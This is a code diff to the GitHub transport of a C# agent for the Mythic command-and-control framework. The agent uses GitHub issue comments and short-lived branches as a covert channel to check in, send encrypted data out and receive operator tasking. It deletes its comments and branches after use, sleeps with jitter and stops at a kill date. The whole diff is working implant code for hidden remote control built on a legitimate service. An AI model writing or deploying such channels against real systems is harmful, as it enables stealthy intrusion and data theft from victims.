@@ -27,61 +27,108 @@ namespace Agent.Profiles
 
         private CancellationTokenSource cancellationTokenSource { get; set; } = new CancellationTokenSource();
         private static readonly GitHubClient client = new GitHubClient(new ProductHeaderValue("ApiClient"));
-        private const string GITHUB_TOKEN = "";
-        private const string OWNER = "";
-        private const string REPO = "";
-        private const int SERVER_ISSUE = 1;
-        private const int CLIENT_ISSUE = 2;
-        private const string URL = $"https://api.github.com/repos/{OWNER}/{REPO}/issues";
-        
+        private const string DEFAULT_BRANCH_FALLBACK = "main";
+        private const string SERVER_FILE_PATH = "server.txt";
+        private const string CLIENT_FILE_PATH = "client.txt";
+        private readonly IGitHubClient _client;
+        private readonly string _owner;
+        private readonly string _repo;
+        private readonly int _serverIssue;
+        private readonly int _clientIssue;
+        private readonly int _pollDelayMs;
+        private string? _defaultBranch;
+
         public GitHub(IAgentConfig config, ICryptoManager crypto, ILogger logger, IMessageManager messageManager)
+            : this(config, crypto, logger, messageManager, GitHubProfileConfig.Default)
+        {
+        }
+
+        internal GitHub(IAgentConfig config, ICryptoManager crypto, ILogger logger, IMessageManager messageManager, GitHubProfileConfig profileConfig)
+        {
+            ArgumentNullException.ThrowIfNull(profileConfig);
+
+            this.crypt = crypto;
+            this.agentConfig = config;
+            this.logger = logger;
+            this.messageManager = messageManager;
+
+            if (!string.IsNullOrEmpty(profileConfig.Token))
+            {
+                client.Credentials = new Credentials(profileConfig.Token);
+            }
+            this._client = client;
+            this._owner = profileConfig.Owner;
+            this._repo = profileConfig.Repo;
+            this._serverIssue = profileConfig.ServerIssue;
+            this._clientIssue = profileConfig.ClientIssue;
+            this._pollDelayMs = 3000;
+        }
+
+        internal GitHub(IAgentConfig config, ICryptoManager crypto, ILogger logger, IMessageManager messageManager, IGitHubClient gitHubClient, string owner, string repo, int serverIssue, int clientIssue, int pollDelayMs = 3000, int maxAttempts = 10)
         {
             this.crypt = crypto;
             this.agentConfig = config;
+            this.logger = logger;
             this.messageManager = messageManager;
-
-            var tokenAuth = new Credentials(GITHUB_TOKEN);
-            client.Credentials = tokenAuth;
+            this._client = gitHubClient;
+            this._owner = owner;
+            this._repo = repo;
+            this._serverIssue = serverIssue;
+            this._clientIssue = clientIssue;
+            this._pollDelayMs = pollDelayMs;
+            this.maxAttempts = maxAttempts;
         }
 
         public async Task<CheckinResponse> Checkin(Checkin checkin)
         {
-            // Post Checkin
-            Console.WriteLine($"Checkin UUID: {agentConfig.uuid}");
+            this.logger.Debug($"Checkin UUID: {agentConfig.uuid}");
 
-            // Send Checkin
             string msg = JsonSerializer.Serialize(checkin, CheckinJsonContext.Default.Checkin);
             string checkin_msg = this.crypt.Encrypt(msg);
-            //Console.WriteLine(checkin_msg);
             try
             {
-                var createdComment = await client.Issue.Comment.Create(OWNER, REPO, CLIENT_ISSUE, checkin_msg);
-
+                await _client.Issue.Comment.Create(_owner, _repo, _clientIssue, checkin_msg);
             }
             catch (Exception e)
             {
-                Console.WriteLine($"Error: {e.Message}");
+                this.logger.Debug($"[github] Checkin post error: {e.Message}");
+                return new CheckinResponse() { status = "failed" };
             }
 
-            // Retrieve Checkin Response (cir)
-            int maxAttempts = 3;
-            int currentAttempt = 0;
+            int maxCheckinAttempts = 3;
+            int attempt = 0;
             do
             {
-                // Relax.. wait for Mythic to post a checkin response (cir) to GitHub for the agent to retrieve 
-                await Task.Delay(3000);
+                try
+                {
+                    await Task.Delay(_pollDelayMs, cancellationTokenSource.Token);
+                }
+                catch (OperationCanceledException)
+                {
+                    break;
+                }
 
                 List<string> comments = await GetComments();
-                // there should only be one valid comment returned since it's the checkin response
-                if (comments.Count == 1)
+                if (comments.Count >= 1)
                 {
-                    this.checkedin = true;
-                    this.cir = JsonSerializer.Deserialize<CheckinResponse>(comments[0]);
-                    return this.cir;
+                    try
+                    {
+                        var parsed = JsonSerializer.Deserialize<CheckinResponse>(comments[0]);
+                        if (parsed is not null)
+                        {
+                            this.checkedin = true;
+                            this.cir = parsed;
+                            return this.cir;
+                        }
+                    }
+                    catch (Exception e)
+                    {
+                        this.logger.Debug($"[github] Failed to parse checkin response: {e.Message}");
+                    }
                 }
-                currentAttempt++;
-            } while (currentAttempt <= maxAttempts);
-            
+                attempt++;
+            } while (attempt < maxCheckinAttempts);
+
             return new CheckinResponse()
             {
                 status = "failed"
@@ -90,106 +137,118 @@ namespace Agent.Profiles
 
         public async Task StartBeacon()
         {
-            //Main beacon loop handled here
-            Console.WriteLine($"Start beacon UUID: {agentConfig.uuid}");
+            this.logger.Debug($"Start beacon UUID: {agentConfig.uuid}");
 
+            this.cancellationTokenSource?.Dispose();
             this.cancellationTokenSource = new CancellationTokenSource();
+            string? pendingPayload = null;
+
             while (!cancellationTokenSource.Token.IsCancellationRequested)
             {
-                // Create new branch
-                Console.WriteLine("Creating branch");
-                var baseRef = await client.Git.Reference.Get(OWNER, REPO, $"heads/main");
-                var newBranchRef = new NewReference($"refs/heads/{agentConfig.uuid}", baseRef.Object.Sha);
-                var createdRef = await client.Git.Reference.Create(OWNER, REPO, newBranchRef);
-                string firstCommitHash = createdRef.Object.Sha;
+                if (this.agentConfig.killDate <= DateTime.Now)
+                {
+                    this.StopBeacon();
+                    break;
+                }
 
-                Console.WriteLine("Checking In");
-                // Push get_tasking message to repo for server to retrieve
-                string agentSha = "";
+                bool branchCreated = false;
                 try
                 {
-                    string message = this.crypt.Encrypt(messageManager.GetAgentResponseString());
-                    Console.WriteLine("Message to Mythic!");
-                    Console.WriteLine(message);
-                    var createRequest = new CreateFileRequest(agentConfig.uuid, message, agentConfig.uuid);
-                    var result = await client.Repository.Content.CreateFile(OWNER, REPO, "server.txt", createRequest);
-                    agentSha = result.Commit.Sha;
-                }
-                catch (Exception e)
-                {
-                    Console.WriteLine($"{e.Message}");
-                }
+                    this.logger.Debug("Creating branch");
+                    var baseRef = await GetBaseReferenceAsync();
+                    var newBranchRef = new NewReference($"refs/heads/{agentConfig.uuid}", baseRef.Object.Sha);
+                    await _client.Git.Reference.Create(_owner, _repo, newBranchRef);
+                    branchCreated = true;
 
-                // Wait for Mythic to push response back to GitHub repo
-                Console.WriteLine("Waiting for Mythic to push back");
-                int maxAttempts = 3;
-                int currentAttempt = 0;
-                bool isSuccessful = false;
-                do
-                {
-                    await Task.Delay(3000);
-                    try
+                    this.logger.Debug("Checking In");
+                    string payload = pendingPayload ?? messageManager.GetAgentResponseString();
+                    pendingPayload = payload;
+                    string message = this.crypt.Encrypt(payload);
+                    string agentSha = await UploadServerPayloadAsync(message);
+
+                    this.logger.Debug("Waiting for response");
+                    int maxPollAttempts = 3;
+                    int pollAttempt = 0;
+                    bool isSuccessful = false;
+                    do
                     {
-                        var branch = await client.Repository.Branch.Get(OWNER, REPO, agentConfig.uuid);
-                        if (branch.Commit.Sha != agentSha)
+                        await Task.Delay(_pollDelayMs, cancellationTokenSource.Token);
+                        try
                         {
-                            isSuccessful = true;
+                            var branch = await _client.Repository.Branch.Get(_owner, _repo, agentConfig.uuid);
+                            if (branch.Commit.Sha != agentSha)
+                            {
+                                isSuccessful = true;
+                            }
+                        }
+                        catch (NotFoundException)
+                        {
+                            this.logger.Debug("Response branch not updated yet");
+                        }
+                        catch (Exception ex)
+                        {
+                            this.logger.Debug($"[github] Poll error: {ex.Message}");
+                        }
+                        pollAttempt++;
+                    }
+                    while (!isSuccessful && pollAttempt < maxPollAttempts);
+
+                    this.logger.Debug("Getting response back");
+                    string? encryptedResponse = await ReadClientPayloadAsync(agentConfig.uuid!);
+                    if (!string.IsNullOrEmpty(encryptedResponse))
+                    {
+                        string respPlain = this.crypt.Decrypt(encryptedResponse);
+                        if (!string.IsNullOrEmpty(respPlain))
+                        {
+                            GetTaskingResponse? gtr = JsonSerializer.Deserialize(respPlain, GetTaskingResponseJsonContext.Default.GetTaskingResponse);
+                            if (gtr != null)
+                            {
+                                pendingPayload = null;
+                                this.currentAttempt = 0;
+                                TaskingReceivedArgs tra = new TaskingReceivedArgs(gtr);
+                                this.SetTaskingReceived?.Invoke(this, tra);
+                            }
                         }
                     }
-                    catch (NotFoundException)
-                    {
-                        Console.WriteLine($"Mythic has not pushed client.txt yet");
-                    }
-                    catch (Exception ex)
-                    {
-                        Console.WriteLine($"An error occurred: {ex.Message}");
-                    }
-                    currentAttempt++;
                 }
-                while (!isSuccessful && currentAttempt < maxAttempts);
-
-                // Retrieve get_tasking response from repo
-                Console.WriteLine("Getting response back from Mythic");
-                try
+                catch (OperationCanceledException)
                 {
-                    var fileContents = await client.Repository.Content.GetAllContentsByRef(OWNER, REPO, "client.txt", agentConfig.uuid);
-                    string mythResp = this.crypt.Decrypt(fileContents[0].Content);
-                    Console.WriteLine(mythResp);
-                    GetTaskingResponse gtr = JsonSerializer.Deserialize(mythResp, GetTaskingResponseJsonContext.Default.GetTaskingResponse);
-                    if (gtr != null)
-                    {
-                        TaskingReceivedArgs tra = new TaskingReceivedArgs(gtr);
-                        this.SetTaskingReceived(null, tra);
-                    }
-                }
-                catch (NotFoundException)
-                {
-                    Console.WriteLine($"File 'client.txt' not found in repository '{REPO}' on branch '{agentConfig.uuid}'.");
+                    break;
                 }
                 catch (Exception ex)
                 {
-                    Console.WriteLine($"Error: {ex.Message}");
+                    this.logger.Debug($"[github] Beacon error: {ex.Message}");
+                    this.currentAttempt++;
+                }
+                finally
+                {
+                    if (branchCreated)
+                    {
+                        try
+                        {
+                            await _client.Git.Reference.Delete(_owner, _repo, $"heads/{agentConfig.uuid}");
+                        }
+                        catch (Exception ex)
+                        {
+                            this.logger.Debug($"[github] Branch delete error: {ex.Message}");
+                        }
+                    }
                 }
 
                 if (this.currentAttempt >= this.maxAttempts)
                 {
                     this.cancellationTokenSource.Cancel();
+                    break;
                 }
 
-                // Delete branch
-                Console.WriteLine("Deleting branch");
                 try
                 {
-                    // Delete the branch
-                    await client.Git.Reference.Delete(OWNER, REPO, $"refs/heads/{agentConfig.uuid}");
-                    Console.WriteLine($"Branch '{agentConfig.uuid}' deleted successfully.");
+                    await Task.Delay(Misc.GetSleep(this.agentConfig.sleep, this.agentConfig.jitter) * 1000, cancellationTokenSource.Token);
                 }
-                catch (Exception ex)
+                catch (OperationCanceledException)
                 {
-                    Console.WriteLine($"An error occurred while deleting the branch: {ex.Message}");
+                    break;
                 }
-                // Rest
-                await Task.Delay(Misc.GetSleep(this.agentConfig.sleep, this.agentConfig.jitter) * 1000);
             }
         }
 
@@ -199,37 +258,165 @@ namespace Agent.Profiles
             return true;
         }
 
+        private async Task<Reference> GetBaseReferenceAsync()
+        {
+            string branch = await ResolveDefaultBranchAsync();
+            try
+            {
+                return await _client.Git.Reference.Get(_owner, _repo, $"heads/{branch}");
+            }
+            catch (NotFoundException)
+            {
+                _defaultBranch = null;
+                throw;
+            }
+        }
+
+        private async Task<string> ResolveDefaultBranchAsync()
+        {
+            if (!string.IsNullOrEmpty(_defaultBranch))
+            {
+                return _defaultBranch;
+            }
+
+            Repository repository = await _client.Repository.Get(_owner, _repo);
+            _defaultBranch = string.IsNullOrEmpty(repository?.DefaultBranch)
+                ? DEFAULT_BRANCH_FALLBACK
+                : repository.DefaultBranch;
+            return _defaultBranch;
+        }
+
+        private async Task<string> UploadServerPayloadAsync(string message)
+        {
+            var createRequest = new CreateFileRequest(agentConfig.uuid, message, agentConfig.uuid);
+            try
+            {
+                var createResult = await _client.Repository.Content.CreateFile(_owner, _repo, SERVER_FILE_PATH, createRequest);
+                return createResult.Commit.Sha;
+            }
+            catch (ApiValidationException)
+            {
+                RepositoryContent? existing = await GetFileEntryAsync(SERVER_FILE_PATH, agentConfig.uuid!);
+                if (string.IsNullOrEmpty(existing?.Sha))
+                {
+                    throw;
+                }
+
+                var updateRequest = new UpdateFileRequest(agentConfig.uuid, message, existing.Sha, agentConfig.uuid);
+                var updateResult = await _client.Repository.Content.UpdateFile(_owner, _repo, SERVER_FILE_PATH, updateRequest);
+                return updateResult.Commit.Sha;
+            }
+        }
+
+        private async Task<string?> ReadClientPayloadAsync(string branch)
+        {
+            RepositoryContent? file = await GetFileEntryAsync(CLIENT_FILE_PATH, branch);
+            if (file is null)
+            {
+                return null;
+            }
+
+            if (!string.IsNullOrEmpty(file.Content))
+            {
+                return file.Content;
+            }
+
+            if (string.IsNullOrEmpty(file.Sha))
+            {
+                return null;
+            }
+
+            if (!string.Equals(file.Encoding, "none", StringComparison.OrdinalIgnoreCase) && file.Size <= 0)
+            {
+                return null;
+            }
+
+            Blob blob = await _client.Git.Blob.Get(_owner, _repo, file.Sha);
+            return DecodeBlobContent(blob);
+        }
+
+        private async Task<RepositoryContent?> GetFileEntryAsync(string path, string branch)
+        {
+            try
+            {
+                var fileContents = await _client.Repository.Content.GetAllContentsByRef(_owner, _repo, path, branch);
+                return fileContents is not null && fileContents.Count > 0 ? fileContents[0] : null;
+            }
+            catch (ForbiddenException)
+            {
+                var rootContents = await _client.Repository.Content.GetAllContentsByRef(_owner, _repo, branch);
+                return rootContents?.FirstOrDefault(c =>
+                    string.Equals(c.Path, path, StringComparison.Ordinal) ||
+                    string.Equals(c.Name, path, StringComparison.Ordinal));
+            }
+        }
+
+        private static string? DecodeBlobContent(Blob? blob)
+        {
+            if (string.IsNullOrEmpty(blob?.Content))
+            {
+                return null;
+            }
+
+            if (blob.Encoding == EncodingType.Base64)
+            {
+                return Encoding.UTF8.GetString(Convert.FromBase64String(blob.Content));
+            }
+
+            return blob.Content;
+        }
+
         internal async Task<List<string>> GetComments()
         {
-            // Get all comments
             var comments = new List<string>();
 
             try
             {
-                var all_comments = await client.Issue.Comment.GetAllForIssue(OWNER, REPO, SERVER_ISSUE);
+                var all_comments = await _client.Issue.Comment.GetAllForIssue(_owner, _repo, _serverIssue);
                 foreach (var comment in all_comments)
                 {
-                    // check if message is for us
-                    var msg = Encoding.UTF8.GetString(Convert.FromBase64String(comment.Body));
-                    var payloadUuid = msg.Substring(0, 36);
-                    if (payloadUuid == agentConfig.uuid)
+                    if (string.IsNullOrEmpty(comment?.Body))
                     {
-                        comments.Add(this.crypt.Decrypt(comment.Body));
-                        //delete comment
-                        try
+                        continue;
+                    }
+
+                    try
+                    {
+                        byte[] rawBytes = Convert.FromBase64String(comment.Body);
+                        string msg = Encoding.UTF8.GetString(rawBytes);
+                        if (msg.Length < 36)
                         {
-                            await client.Issue.Comment.Delete(OWNER, REPO, comment.Id);
+                            continue;
                         }
-                        catch (Exception e)
+
+                        string payloadUuid = msg.Substring(0, 36);
+                        if (payloadUuid == agentConfig.uuid)
                         {
-                            Console.WriteLine($"Error: {e.Message}");
+                            string decrypted = this.crypt.Decrypt(comment.Body);
+                            if (!string.IsNullOrEmpty(decrypted))
+                            {
+                                comments.Add(decrypted);
+                            }
+
+                            try
+                            {
+                                await _client.Issue.Comment.Delete(_owner, _repo, comment.Id);
+                            }
+                            catch (Exception e)
+                            {
+                                this.logger.Debug($"[github] Comment delete error: {e.Message}");
+                            }
                         }
+                    }
+                    catch (FormatException)
+                    {
+                        // Ignore non-Base64 comments
                     }
                 }
             }
-            catch (Exception e )
+            catch (Exception e)
             {
-                Console.WriteLine($"Error: {e.Message}");
+                this.logger.Debug($"[github] GetComments error: {e.Message}");
             }
             return comments;
         }
